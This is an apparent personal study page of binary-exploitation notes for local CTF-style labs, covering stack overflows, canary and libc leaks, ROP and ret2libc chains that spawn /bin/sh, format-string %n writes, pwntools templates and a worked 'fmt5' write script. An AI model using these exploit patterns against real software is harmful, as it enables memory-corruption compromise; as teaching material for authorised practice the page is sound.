@@ -1,0 +1,332 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Pwn notes | Ha1qal</title>
+<meta name="description" content="Stack overflows, PIE, canaries, libc leaks, ROP and format strings, in one cheat sheet.">
+<meta name="theme-color" content="#0d111c">
+<meta name="color-scheme" content="dark">
+<link rel="canonical" href="https://ha1qal.github.io/portfolio/notes/pwn-notes/">
+<meta property="og:type" content="article"><meta property="og:title" content="Pwn notes | Ha1qal"><meta property="og:description" content="Stack overflows, PIE, canaries, libc leaks, ROP and format strings, in one cheat sheet."><meta property="og:image" content="https://ha1qal.github.io/portfolio/assets/og.jpg"><meta property="og:url" content="https://ha1qal.github.io/portfolio/notes/pwn-notes/">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="/portfolio/assets/icon.svg" type="image/svg+xml">
+<link rel="preload" href="/portfolio/assets/zen-maru-700.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="/portfolio/assets/site.2d4c7321.css">
+<link rel="alternate" type="application/rss+xml" title="Ha1qal" href="/portfolio/feed.xml">
+<script src="/portfolio/assets/site.4e677d00.js" defer></script>
+<script type="speculationrules">{"prefetch":[{"where":{"href_matches":"/portfolio/*/"},"eagerness":"moderate"}]}</script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top"><nav aria-label="Main"><a class="brand" href="/portfolio/"><img src="/portfolio/assets/icon.svg" width="26" height="26" alt="">Ha1qal</a><a href="/portfolio/writeups/">Writeups</a><a href="/portfolio/notes/" aria-current="page">Notes</a><a href="/portfolio/about/">About</a></nav></header>
+<main id="main">
+<article class="wide"><header><p class="meta"><a href="/portfolio/notes/">Notes</a></p><h1>Pwn notes</h1><p class="lede">Stack overflows, PIE, canaries, libc leaks, ROP and format strings, in one cheat sheet.</p><p class="meta"><time datetime="2026-10-16">16 Oct 2026</time><i></i>8 min read</p></header>
+<details class="toc"><summary>On this page</summary><nav aria-label="On this page"><ol><li><a href="#1-must-remember-calculations">1. Must-remember calculations</a></li><li><a href="#2-stack-basics">2. Stack basics</a></li><li><a href="#3-buffer-overflow--ret2win">3. Buffer overflow / ret2win</a></li><li><a href="#4-format-string-canary-leaks">4. Format-string canary leaks</a></li><li><a href="#5-got-plt-and-libc">5. GOT, PLT, and libc</a></li><li><a href="#6-rop-gadgets">6. ROP gadgets</a></li><li><a href="#7-format-string-fundamentals">7. Format-string fundamentals</a></li><li><a href="#8-format-string-writes-and-printed-counts">8. Format-string writes and printed counts</a></li><li><a href="#9-variable-size-address-and-packing">9. Variable size, address, and packing</a></li><li><a href="#10-minimal-pwntools-script">10. Minimal Pwntools script</a></li><li><a href="#11-my-fmt5-arbitrary-write-lab">11. My fmt5 arbitrary write lab</a></li><li><a href="#12-useful-terminal-and-gdb-commands">12. Useful terminal and GDB commands</a></li><li><a href="#13-quick-pwn-challenge-workflow">13. Quick Pwn challenge workflow</a></li></ol></nav></details><div class="prose">
+<p>Practical reference for the local Pwn lessons: stack overflows, PIE/ASLR, canaries, GOT/PLT, libc leaks, ROP, and format strings.</p>
+<blockquote>
+<p><strong>Golden rule:</strong> <code>leaked address - known offset = base address</code>. Addresses, offsets, and argument positions differ between binaries. Verify them; don&#39;t copy them blindly.</p>
+</blockquote>
+<h2 id="1-must-remember-calculations"><a href="#1-must-remember-calculations">1. Must-remember calculations</a></h2>
+<h3 id="pie-base"><a href="#pie-base">PIE base</a></h3>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>PIE base = leaked function address - function offset
+function runtime address = PIE base + function offset</code></pre></div>
+<div class="code"><div class="bar"><span>python</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>elf.<span class="hljs-property">address</span> = leaked_main - elf.<span class="hljs-property">sym</span>.<span class="hljs-property">main</span>
+win = elf.<span class="hljs-property">sym</span>.<span class="hljs-property">win</span>  <span class="hljs-comment"># Automatically relocated after setting elf.address</span></code></pre></div>
+<h3 id="libc-base"><a href="#libc-base">libc base</a></h3>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>libc base = leaked libc function address - libc function offset</code></pre></div>
+<div class="code"><div class="bar"><span>python</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>libc.<span class="hljs-property">address</span> = leaked_puts - libc.<span class="hljs-property">sym</span>.<span class="hljs-property">puts</span>
+system = libc.<span class="hljs-property">sym</span>.<span class="hljs-property">system</span>
+binsh = <span class="hljs-built_in">next</span>(libc.<span class="hljs-title function_ invoke__">search</span>(<span class="hljs-string">b&quot;/bin/sh\x00&quot;</span>))</code></pre></div>
+<ul>
+<li>The binary and libc normally have <strong>different base addresses</strong>.</li>
+<li>With ASLR enabled, use leaks from the <strong>same running process</strong> that you exploit.</li>
+<li><code>elf.sym.main</code> and <code>libc.sym.puts</code> are symbol offsets until their ELF object&#39;s <code>.address</code> has been set.</li>
+</ul>
+<hr>
+<h2 id="2-stack-basics"><a href="#2-stack-basics">2. Stack basics</a></h2>
+<ul>
+<li><strong>RIP</strong> — Instruction pointer: current execution address.</li>
+<li><strong>RSP</strong> — Stack pointer: current top of the stack.</li>
+<li><strong>RBP</strong> — Frame pointer in functions that use a conventional stack frame.</li>
+<li><strong><code>[rbp]</code></strong> — Saved old RBP in that conventional frame.</li>
+<li><strong><code>[rbp+8]</code></strong> — Saved return address in that conventional frame.</li>
+<li><strong><code>ret</code></strong> — Pops an address from the stack into RIP.</li>
+<li><strong><code>pop rdi</code></strong> — Pops 8 bytes from the stack into RDI.</li>
+</ul>
+<p>Typical canary-protected stack frame (actual offsets may differ):</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Lower memory addresses
+┌────────────────────────┐
+│ Buffer / local data    │  &lt;- input fills this
+├────────────────────────┤
+│ Alignment / padding    │  &lt;- if any
+├────────────────────────┤
+│ Canary (8 bytes)       │  &lt;- must preserve its original value
+├────────────────────────┤
+│ Saved RBP (8 bytes)    │
+├────────────────────────┤
+│ Saved RIP (8 bytes)    │  &lt;- overwrite with chosen return address
+└────────────────────────┘
+Higher memory addresses</code></pre></div>
+<p><strong>Important:</strong> Buffer-to-canary offset and buffer-to-RIP offset are different. Derive them from the actual binary using GDB, disassembly, or controlled tests.</p>
+<hr>
+<h2 id="3-buffer-overflow--ret2win"><a href="#3-buffer-overflow--ret2win">3. Buffer overflow / ret2win</a></h2>
+<p>Minimal ret2win pattern when the saved RIP offset is confirmed to be 40 bytes:</p>
+<div class="code"><div class="bar"><span>python</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>payload = <span class="hljs-string">b&quot;A&quot;</span> * <span class="hljs-number">40</span>
+payload += p64(elf.<span class="hljs-property">sym</span>.<span class="hljs-property">win</span>)</code></pre></div>
+<p>With a stack canary, preserve the original canary value:</p>
+<div class="code"><div class="bar"><span>python</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>payload = <span class="hljs-string">b&quot;A&quot;</span> * offset_to_canary
+payload += p64(canary)
+payload += <span class="hljs-string">b&quot;B&quot;</span> * <span class="hljs-number">8</span>        <span class="hljs-comment"># Saved RBP, *if* it immediately follows canary</span>
+payload += p64(elf.<span class="hljs-property">sym</span>.<span class="hljs-property">win</span>)</code></pre></div>
+<p>A corrupted canary normally triggers <code>*** stack smashing detected ***</code> instead of letting the function return. Canary bypass requires the right canary <strong>and</strong> a correctly laid-out payload.</p>
+<hr>
+<h2 id="4-format-string-canary-leaks"><a href="#4-format-string-canary-leaks">4. Format-string canary leaks</a></h2>
+<p>Sometimes <code>printf(input)</code> allows a leak such as:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>%15$p
+%16$p
+%17$p</code></pre></div>
+<p>There is <strong>no universal canary position</strong>. Find and verify the index for the actual binary. A typical Linux x86-64 stack canary is 8 bytes and has a zero least-significant byte, but that pattern alone does not prove the value is the canary.</p>
+<p>Typical flow:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>1. Leak canary using a format string.
+2. Leak PIE or libc addresses if needed.
+3. Calculate the bases and target addresses.
+4. Overflow the buffer.
+5. Write the exact canary back at its original location.
+6. Overwrite saved RIP and execute win() or ROP.</code></pre></div>
+<hr>
+<h2 id="5-got-plt-and-libc"><a href="#5-got-plt-and-libc">5. GOT, PLT, and libc</a></h2>
+<ul>
+<li><strong>PLT:</strong> Executable trampoline/code used to call a dynamically linked function.</li>
+<li><strong>GOT:</strong> Table of memory slots used by dynamic linking, often containing resolved function addresses.</li>
+<li><strong>libc:</strong> Shared library implementing functions such as <code>puts</code>, <code>printf</code>, and <code>system</code>.</li>
+</ul>
+<div class="code"><div class="bar"><span>python</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>elf.<span class="hljs-property">pl</span>t[<span class="hljs-string">&quot;puts&quot;</span>]  <span class="hljs-comment"># Address of code used to call puts()</span>
+elf.<span class="hljs-property">go</span>t[<span class="hljs-string">&quot;puts&quot;</span>]  <span class="hljs-comment"># Address of the GOT slot for puts()</span></code></pre></div>
+<p>The <strong>address of the GOT slot</strong> is not the same as the <strong>libc function address stored in that slot</strong>.</p>
+<p>If an arbitrary-read primitive returns the 8 bytes inside a resolved <code>puts@got</code>:</p>
+<div class="code"><div class="bar"><span>python</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>leaked_puts = u64(p.<span class="hljs-title function_ invoke__">recvn</span>(<span class="hljs-number">8</span>))
+libc.<span class="hljs-property">address</span> = leaked_puts - libc.<span class="hljs-property">sym</span>.<span class="hljs-property">puts</span></code></pre></div>
+<p>Note: The GOT entry must be resolved to the real function for this libc-base calculation to work; lazy linking may not yet have resolved it.</p>
+<hr>
+<h2 id="6-rop-gadgets"><a href="#6-rop-gadgets">6. ROP gadgets</a></h2>
+<h3 id="linux-x86-64-function-call-arguments"><a href="#linux-x86-64-function-call-arguments">Linux x86-64 function-call arguments</a></h3>
+<div class="table" tabindex="0"><table><thead><tr><th>Argument</th><th>Register</th></tr></thead><tbody><tr><td>1st</td><td>RDI</td></tr><tr><td>2nd</td><td>RSI</td></tr><tr><td>3rd</td><td>RDX</td></tr><tr><td>4th</td><td>RCX</td></tr><tr><td>5th</td><td>R8</td></tr><tr><td>6th</td><td>R9</td></tr></tbody></table></div>
+<p><em>These registers apply to normal System V AMD64 function calls; Linux syscalls have some different conventions.</em></p>
+<div class="code"><div class="bar"><span>asm</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">pop</span> <span class="hljs-built_in">rdi</span><span class="hljs-comment">; ret    ; Put next stack value in first argument register</span>
+<span class="hljs-keyword">pop</span> <span class="hljs-built_in">rsi</span><span class="hljs-comment">; ret    ; Put next stack value in second argument register</span>
+<span class="hljs-keyword">pop</span> <span class="hljs-built_in">rdx</span><span class="hljs-comment">; ret    ; Put next stack value in third argument register</span>
+<span class="hljs-keyword">ret</span>             <span class="hljs-comment">; Advance stack by 8 bytes; may fix alignment</span></code></pre></div>
+<h3 id="find-gadgets-with-pwntools"><a href="#find-gadgets-with-pwntools">Find gadgets with Pwntools</a></h3>
+<div class="code"><div class="bar"><span>python</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">from</span> pwn <span class="hljs-keyword">import</span> *
+
+elf = context.<span class="hljs-property">binary</span> = ELF(<span class="hljs-string">&quot;./chall&quot;</span>, checksec=<span class="hljs-literal">False</span>)
+rop = ROP(elf)
+
+pop_rdi = rop.<span class="hljs-title function_ invoke__">find_gadget</span>([<span class="hljs-string">&quot;pop rdi&quot;</span>, <span class="hljs-string">&quot;ret&quot;</span>])
+ret = rop.<span class="hljs-title function_ invoke__">find_gadget</span>([<span class="hljs-string">&quot;ret&quot;</span>])
+
+<span class="hljs-comment"># Use .address only after checking that a gadget was found.</span>
+<span class="hljs-keyword">if</span> pop_rdi <span class="hljs-keyword">is</span> <span class="hljs-keyword">not</span> <span class="hljs-literal">None</span>:
+    pop_rdi = pop_rdi.<span class="hljs-property">address</span>
+<span class="hljs-keyword">if</span> ret <span class="hljs-keyword">is</span> <span class="hljs-keyword">not</span> <span class="hljs-literal">None</span>:
+    ret = ret.<span class="hljs-property">address</span></code></pre></div>
+<p>For PIE, set <code>elf.address</code> to the leaked runtime base before using gadget addresses in the payload.</p>
+<p>If your binary lacks a gadget, search libc instead:</p>
+<div class="code"><div class="bar"><span>python</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>libc = ELF(<span class="hljs-string">&quot;/path/to/libc.so.6&quot;</span>, checksec=<span class="hljs-literal">False</span>)
+libc.<span class="hljs-property">address</span> = leaked_puts - libc.<span class="hljs-property">sym</span>.<span class="hljs-property">puts</span>
+pop_rdi = ROP(libc).<span class="hljs-title function_ invoke__">find_gadget</span>([<span class="hljs-string">&quot;pop rdi&quot;</span>, <span class="hljs-string">&quot;ret&quot;</span>]).<span class="hljs-property">address</span></code></pre></div>
+<h3 id="gadget-finding-commands"><a href="#gadget-finding-commands">Gadget-finding commands</a></h3>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ROPgadget <span class="hljs-attr">--binary</span> ./chall
+ROPgadget <span class="hljs-attr">--binary</span> ./chall | grep <span class="hljs-string">&#x27;pop rdi&#x27;</span>
+ropper <span class="hljs-attr">--file</span> ./chall <span class="hljs-attr">--search</span> <span class="hljs-string">&#x27;pop rdi; ret&#x27;</span></code></pre></div>
+<h3 id="basic-ret2libc-chain"><a href="#basic-ret2libc-chain">Basic ret2libc chain</a></h3>
+<div class="code"><div class="bar"><span>python</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>payload = <span class="hljs-string">b&quot;A&quot;</span> * offset_to_rip
+payload += p64(ret)        <span class="hljs-comment"># Optional alignment gadget when needed</span>
+payload += p64(pop_rdi)
+payload += p64(binsh)
+payload += p64(system)</code></pre></div>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ret (alignment, if needed)
+  ↓
+pop rdi; ret
+  ↓
+RDI = address of &quot;/bin/sh&quot;
+  ↓
+system()
+  ↓
+system(&quot;/bin/sh&quot;)</code></pre></div>
+<p>A standalone alignment <code>ret</code> isn&#39;t always necessary; diagnose stack alignment based on the actual chain.</p>
+<hr>
+<h2 id="7-format-string-fundamentals"><a href="#7-format-string-fundamentals">7. Format-string fundamentals</a></h2>
+<div class="code"><div class="bar"><span>c</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">printf</span>(<span class="hljs-string">&quot;%s&quot;</span>, input); <span class="hljs-comment">// Safe pattern: input treated as data</span>
+<span class="hljs-built_in">printf</span>(input);       <span class="hljs-comment">// Vulnerable: input treated as format instructions</span></code></pre></div>
+<div class="table" tabindex="0"><table><thead><tr><th>Specifier</th><th>Meaning</th></tr></thead><tbody><tr><td><code>%p</code></td><td>Print a pointer value</td></tr><tr><td><code>%x</code></td><td>Print an unsigned integer in hexadecimal</td></tr><tr><td><code>%s</code></td><td>Treat an argument as a pointer; read a C string there</td></tr><tr><td><code>%n</code></td><td>Write printed-character count as an <code>int</code> (typically 4 bytes)</td></tr><tr><td><code>%hn</code></td><td>Write count as a <code>short</code> (typically 2 bytes)</td></tr><tr><td><code>%hhn</code></td><td>Write count as a <code>char</code> (1 byte)</td></tr><tr><td><code>%lln</code></td><td>Write count as a <code>long long</code> (typically 8 bytes)</td></tr></tbody></table></div>
+<h3 id="positional-arguments"><a href="#positional-arguments">Positional arguments</a></h3>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>%1$p    Print argument 1 as a pointer
+%6$p    Print argument 6 as a pointer
+%7$s    Read a string using the pointer from argument 7
+%8$hhn  Write one byte to the address supplied by argument 8</code></pre></div>
+<h3 id="find-where-your-input-appears"><a href="#find-where-your-input-appears">Find where your input appears</a></h3>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>AAAABBBB|%6$p|%7$p|%8$p</code></pre></div>
+<p>Look for <code>0x4242424241414141</code> (the bytes of <code>AAAABBBB</code> interpreted as little-endian). If this appears for <code>%6$p</code>, the first 8 bytes of the input can be interpreted as argument 6 <strong>in that specific binary</strong>.</p>
+<p>The positional index is <strong>not</strong> a memory address. <code>printf(input)</code> with too few arguments is undefined behavior; these discoveries are properties of a particular compiled binary/run.</p>
+<hr>
+<h2 id="8-format-string-writes-and-printed-counts"><a href="#8-format-string-writes-and-printed-counts">8. Format-string writes and printed counts</a></h2>
+<p><code>%n</code> writes the <strong>number of characters printed so far by this same <code>printf</code> call</strong>.</p>
+<p>Example when argument 1 is a valid pointer:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>AAAA%1$n      -&gt; writes 4
+%2$25c%1$n    -&gt; writes 25 (24 padding spaces + one character)</code></pre></div>
+<p>The field width <strong>includes</strong> the character (<code>25</code> = 24 spaces + <code>X</code>, not 25 spaces + <code>X</code>).</p>
+<h3 id="sizes-and-count-wrapping"><a href="#sizes-and-count-wrapping">Sizes and count wrapping</a></h3>
+<div class="table" tabindex="0"><table><thead><tr><th>Format</th><th>Bytes written</th><th>Low bits stored</th></tr></thead><tbody><tr><td><code>%hhn</code></td><td>1</td><td>8 bits (mod 256)</td></tr><tr><td><code>%hn</code></td><td>2</td><td>16 bits (mod 65,536)</td></tr><tr><td><code>%n</code></td><td>Typically 4</td><td>32 bits</td></tr><tr><td><code>%lln</code></td><td>Typically 8</td><td>64 bits</td></tr></tbody></table></div>
+<p>For a printed count of 300 (<code>0x12c</code>):</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>%hhn -&gt; 0x2c (44)
+%hn  -&gt; 0x012c (300)
+%n   -&gt; 0x0000012c (300)</code></pre></div>
+<p>Use the write size appropriate for the target. Writing 4 bytes through <code>%n</code> to a 1-byte <code>unsigned char</code> can corrupt the next 3 bytes.</p>
+<p>For a target such as <code>0x12345678</code> on little-endian x86-64, the bytes in memory are <code>78 56 34 12</code>. It can sometimes be constructed with four <code>%hhn</code> writes or two <code>%hn</code> writes at adjacent addresses.</p>
+<hr>
+<h2 id="9-variable-size-address-and-packing"><a href="#9-variable-size-address-and-packing">9. Variable size, address, and packing</a></h2>
+<div class="code"><div class="bar"><span>c</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-type">unsigned</span> <span class="hljs-type">char</span> approved = <span class="hljs-number">0</span>;</code></pre></div>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Address of approved = 0x404049   (WHERE it lives)
+Size of approved    = 1 byte     (HOW MUCH memory it occupies)</code></pre></div>
+<p>The number of hexadecimal digits in an address <strong>does not tell you the variable&#39;s size</strong>.</p>
+<p>On typical Linux x86-64:</p>
+<div class="table" tabindex="0"><table><thead><tr><th>C type</th><th>Typical size</th></tr></thead><tbody><tr><td><code>char</code> / <code>unsigned char</code></td><td>1 byte</td></tr><tr><td><code>short</code></td><td>2 bytes</td></tr><tr><td><code>int</code></td><td>4 bytes</td></tr><tr><td><code>long</code></td><td>8 bytes</td></tr><tr><td><code>long long</code></td><td>8 bytes</td></tr></tbody></table></div>
+<p>Check with GDB (if debug information is available):</p>
+<div class="code"><div class="bar"><span>gdb</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>p sizeof(approved)</code></pre></div>
+<p>Or inspect symbol metadata:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>readelf <span class="hljs-attr">-sW</span> ./chall | grep <span class="hljs-string">&#x27; approved$&#x27;</span></code></pre></div>
+<h3 id="p64--u64"><a href="#p64--u64"><code>p64()</code> / <code>u64()</code></a></h3>
+<div class="code"><div class="bar"><span>python</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>p64(<span class="hljs-number">0x404049</span>)
+<span class="hljs-comment"># b&#x27;I@@\x00\x00\x00\x00\x00&#x27;</span>
+<span class="hljs-comment"># Hex bytes: 49 40 40 00 00 00 00 00</span></code></pre></div>
+<ul>
+<li><code>p64()</code> packs an <strong>integer address</strong> into 8 bytes (little-endian for amd64).</li>
+<li><code>u64()</code> unpacks 8 bytes back into an integer.</li>
+<li><code>%hhn</code> writes <strong>1 byte at the pointed-to address</strong>.</li>
+<li>An 8-byte address can point to a <strong>1-byte variable</strong>.</li>
+</ul>
+<hr>
+<h2 id="10-minimal-pwntools-script"><a href="#10-minimal-pwntools-script">10. Minimal Pwntools script</a></h2>
+<div class="code"><div class="bar"><span>python</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">from</span> pwn <span class="hljs-keyword">import</span> *
+
+elf = context.<span class="hljs-property">binary</span> = ELF(<span class="hljs-string">&quot;./chall&quot;</span>, checksec=<span class="hljs-literal">False</span>)
+context.<span class="hljs-property">log_level</span> = <span class="hljs-string">&quot;error&quot;</span>
+
+p = process(elf.<span class="hljs-property">path</span>)
+
+<span class="hljs-comment"># Receive / parse leaks here.</span>
+<span class="hljs-comment"># Calculate PIE/libc bases here.</span>
+<span class="hljs-comment"># Build payload using verified offsets.</span>
+
+payload = <span class="hljs-string">b&quot;A&quot;</span> * offset_to_rip
+payload += p64(target_address)
+
+p.<span class="hljs-title function_ invoke__">sendafter</span>(<span class="hljs-string">b&quot;Input:&quot;</span>, payload)
+p.<span class="hljs-title function_ invoke__">interactive</span>()</code></pre></div>
+<h3 id="common-helpers"><a href="#common-helpers">Common helpers</a></h3>
+<div class="code"><div class="bar"><span>python</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>p.<span class="hljs-title function_ invoke__">recvline</span>()                     <span class="hljs-comment"># Read one line</span>
+p.<span class="hljs-title function_ invoke__">recvuntil</span>(<span class="hljs-string">b&quot;&gt; &quot;</span>)              <span class="hljs-comment"># Receive through delimiter</span>
+p.<span class="hljs-title function_ invoke__">recvn</span>(<span class="hljs-number">8</span>)                       <span class="hljs-comment"># Receive exactly 8 bytes</span>
+p.<span class="hljs-title function_ invoke__">send</span>(payload)                  <span class="hljs-comment"># Send bytes</span>
+p.<span class="hljs-title function_ invoke__">sendline</span>(payload)              <span class="hljs-comment"># Send bytes + newline</span>
+p.<span class="hljs-title function_ invoke__">sendafter</span>(<span class="hljs-string">b&quot;&gt; &quot;</span>, payload)      <span class="hljs-comment"># Wait then send</span>
+p.<span class="hljs-title function_ invoke__">sendlineafter</span>(<span class="hljs-string">b&quot;&gt; &quot;</span>, payload)  <span class="hljs-comment"># Wait then sendline</span>
+p.<span class="hljs-title function_ invoke__">interactive</span>()                  <span class="hljs-comment"># Interact with a running process</span>
+p.<span class="hljs-title function_ invoke__">recvall</span>()                      <span class="hljs-comment"># Read until EOF</span>
+
+p64(address)                     <span class="hljs-comment"># Integer -&gt; 8 bytes</span>
+u64(data)                        <span class="hljs-comment"># 8 bytes -&gt; integer</span>
+<span class="hljs-built_in">int</span>(<span class="hljs-string">b&quot;0x401156&quot;</span>, <span class="hljs-number">16</span>)             <span class="hljs-comment"># Hex text -&gt; integer</span>
+<span class="hljs-built_in">hex</span>(address)                     <span class="hljs-comment"># Integer -&gt; hex text</span></code></pre></div>
+<h3 id="pie--got--libc-base-template"><a href="#pie--got--libc-base-template">PIE + GOT + libc base template</a></h3>
+<div class="code"><div class="bar"><span>python</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">from</span> pwn <span class="hljs-keyword">import</span> *
+
+elf = context.<span class="hljs-property">binary</span> = ELF(<span class="hljs-string">&quot;./chall&quot;</span>, checksec=<span class="hljs-literal">False</span>)
+libc = ELF(<span class="hljs-string">&quot;/path/to/libc.so.6&quot;</span>, checksec=<span class="hljs-literal">False</span>)
+p = process(elf.<span class="hljs-property">path</span>)
+
+<span class="hljs-comment"># These must be obtained from actual vulnerabilities in this SAME process:</span>
+leaked_main = ...
+leaked_puts = ...
+
+elf.<span class="hljs-property">address</span> = leaked_main - elf.<span class="hljs-property">sym</span>.<span class="hljs-property">main</span>
+libc.<span class="hljs-property">address</span> = leaked_puts - libc.<span class="hljs-property">sym</span>.<span class="hljs-property">puts</span>
+
+pop_rdi = ROP(libc).<span class="hljs-title function_ invoke__">find_gadget</span>([<span class="hljs-string">&quot;pop rdi&quot;</span>, <span class="hljs-string">&quot;ret&quot;</span>]).<span class="hljs-property">address</span>
+system = libc.<span class="hljs-property">sym</span>.<span class="hljs-property">system</span>
+binsh = <span class="hljs-built_in">next</span>(libc.<span class="hljs-title function_ invoke__">search</span>(<span class="hljs-string">b&quot;/bin/sh\x00&quot;</span>))</code></pre></div>
+<p>This is a <strong>template, not a universal exploit</strong>. Each challenge has different I/O prompts, leaks, offsets, and binary mitigations.</p>
+<hr>
+<h2 id="11-my-fmt5-arbitrary-write-lab"><a href="#11-my-fmt5-arbitrary-write-lab">11. My <code>fmt5</code> arbitrary write lab</a></h2>
+<div class="code"><div class="bar"><span>python</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">from</span> pwn <span class="hljs-keyword">import</span> *
+
+elf = context.<span class="hljs-property">binary</span> = ELF(<span class="hljs-string">&quot;./fmt5&quot;</span>, checksec=<span class="hljs-literal">False</span>)
+context.<span class="hljs-property">log_level</span> = <span class="hljs-string">&quot;error&quot;</span>
+p = process(elf.<span class="hljs-property">path</span>)
+
+payload = <span class="hljs-string">b&quot;%1$65c%8$hhn&quot;</span>
+payload = payload.<span class="hljs-title function_ invoke__">ljust</span>(<span class="hljs-number">16</span>, <span class="hljs-string">b&quot;\x00&quot;</span>)
+payload += p64(elf.<span class="hljs-property">sym</span>.<span class="hljs-property">approved</span>)
+
+p.<span class="hljs-title function_ invoke__">sendlineafter</span>(<span class="hljs-string">b&quot;Enter your input:\n&quot;</span>, payload)
+<span class="hljs-built_in">print</span>(p.<span class="hljs-title function_ invoke__">recvall</span>().<span class="hljs-title function_ invoke__">decode</span>(<span class="hljs-string">&quot;latin-1&quot;</span>))</code></pre></div>
+<p>Explanation:</p>
+<ol>
+<li><code>%1$65c</code> prints a field <strong>65 characters wide</strong>.</li>
+<li><code>%8$hhn</code> writes the printed count (<code>65</code>) as <strong>one byte</strong> through the pointer at argument 8.</li>
+<li><code>.ljust(16, b&quot;\x00&quot;)</code> puts the next data on the intended 8-byte boundary and terminates the format string.</li>
+<li><code>p64(elf.sym.approved)</code> supplies the <strong>address</strong> of the 1-byte <code>approved</code> variable.</li>
+<li><code>approved</code> becomes <code>65</code>, allowing the program to call <code>win()</code>.</li>
+</ol>
+<p>The offset, address, and argument position are <strong>specific to <code>fmt5</code></strong>.</p>
+<hr>
+<h2 id="12-useful-terminal-and-gdb-commands"><a href="#12-useful-terminal-and-gdb-commands">12. Useful terminal and GDB commands</a></h2>
+<h3 id="terminal"><a href="#terminal">Terminal</a></h3>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>file ./chall
+checksec <span class="hljs-attr">--file</span>=./chall
+nm <span class="hljs-attr">-n</span> ./chall | grep <span class="hljs-string">&#x27; win$&#x27;</span>
+nm <span class="hljs-attr">-n</span> ./chall | grep <span class="hljs-string">&#x27; main$&#x27;</span>
+readelf <span class="hljs-attr">-sW</span> ./chall
+objdump <span class="hljs-attr">-d</span> <span class="hljs-attr">-M</span> intel ./chall
+objdump <span class="hljs-attr">-R</span> ./chall
+ROPgadget <span class="hljs-attr">--binary</span> ./chall</code></pre></div>
+<h3 id="gdb--pwndbg"><a href="#gdb--pwndbg">GDB / Pwndbg</a></h3>
+<div class="code"><div class="bar"><span>gdb</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>set context-sections ''
+break main
+run
+info registers rip rsp rbp rdi
+x/8gx $rsp
+x/gx $rbp+8
+disassemble vulnerable
+p/x &amp;win
+p sizeof(approved)</code></pre></div>
+<p>For a conventional stack-canary frame, <code>x/gx $rbp-8</code> <strong>may</strong> display the canary. Verify its actual location from disassembly first.</p>
+<hr>
+<h2 id="13-quick-pwn-challenge-workflow"><a href="#13-quick-pwn-challenge-workflow">13. Quick Pwn challenge workflow</a></h2>
+<ol>
+<li>Inspect the binary: <code>file</code>, <code>checksec</code>, <code>nm</code>, <code>objdump</code>.</li>
+<li>Identify where input is read: <code>read</code>, <code>gets</code>, <code>fgets</code>, <code>scanf</code>, etc.</li>
+<li>Look for memory bugs: overflow, <code>printf(input)</code>, arbitrary read/write.</li>
+<li>Determine the canary value if there is one and you need to overwrite past it.</li>
+<li>Find the saved RIP offset or format-string argument position.</li>
+<li>Determine whether PIE/libc address leaks are needed.</li>
+<li>Calculate real runtime addresses using <code>leak - offset = base</code>.</li>
+<li>Build the smallest payload that targets the intended behavior.</li>
+<li>Verify success with the actual flag, <code>win()</code> output, or commands executed in the shell.</li>
+</ol>
+<h3 id="four-ideas-to-memorize-first"><a href="#four-ideas-to-memorize-first">Four ideas to memorize first</a></h3>
+<ol>
+<li><strong><code>leak - offset = base</code></strong> (for PIE and libc).</li>
+<li><strong><code>p64(address)</code> packs a pointer; the pointed-to variable may have a different size.</strong></li>
+<li><strong><code>pop rdi; ret</code> places a first argument into RDI before returning into a function.</strong></li>
+<li><strong><code>%n</code> writes the number of characters already printed, using a pointer argument.</strong></li>
+</ol>
+<p><em>Practice only on binaries and environments you&#39;re authorized to test.</em></p>
+</div>
